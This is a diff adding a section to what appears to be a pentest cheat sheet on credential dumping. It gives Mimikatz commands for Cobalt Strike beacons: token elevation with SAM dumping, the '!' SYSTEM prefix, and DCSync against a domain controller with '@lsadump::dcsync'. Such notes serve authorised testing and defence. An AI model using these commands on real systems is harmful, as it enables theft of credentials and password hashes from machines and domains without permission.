@@ -56,6 +56,16 @@ privilege::debug
 lsadump::lsa /inject
 ```
 
+### Mimikatz CS
+
+* Mimikatz executes in a temporary process that is then destroyed. So you need to chain commands together. 
+
+`mimikatz token::elevate ; lsadump::sam`
+
+* To elevate the beacon to SYSTEM append `!` to the command like `!lsadump::sam`
+
+* To do a dcsync the `@` caracter is needed to interact with the remote system `mimikatz @lsadump::dcsync /user:<username>
+
 ## Impacket
 
 - With domain admin user:
